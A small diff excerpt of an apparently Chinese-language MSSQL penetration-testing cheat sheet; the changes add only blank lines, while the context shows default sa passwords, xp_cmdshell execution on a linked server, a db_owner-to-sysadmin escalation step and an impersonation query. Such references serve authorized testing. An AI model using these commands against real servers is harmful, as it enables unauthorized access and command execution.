@@ -16,6 +16,7 @@ sqsh -S TARGET -U sa -P PASSWORD
 ```
 
 ### 默认/弱口令
+
 ```
 sa : (空)
 sa : sa
@@ -66,6 +67,7 @@ EXEC ('xp_cmdshell ''whoami''') AT [LINKED_SERVER];
 ## 6. 提权
 
 ### 从 db_owner 到 sysadmin
+
 ```sql
 -- 如果是 db_owner 但不是 sysadmin
 USE msdb;  -- 或其他可信数据库
@@ -74,6 +76,7 @@ EXEC sp_addrolemember 'db_owner', 'PUBLIC';
 ```
 
 ### 模拟其他账户
+
 ```sql
 -- 检查可模拟的登录
 SELECT * FROM sys.server_permissions WHERE permission_name = 'IMPERSONATE';
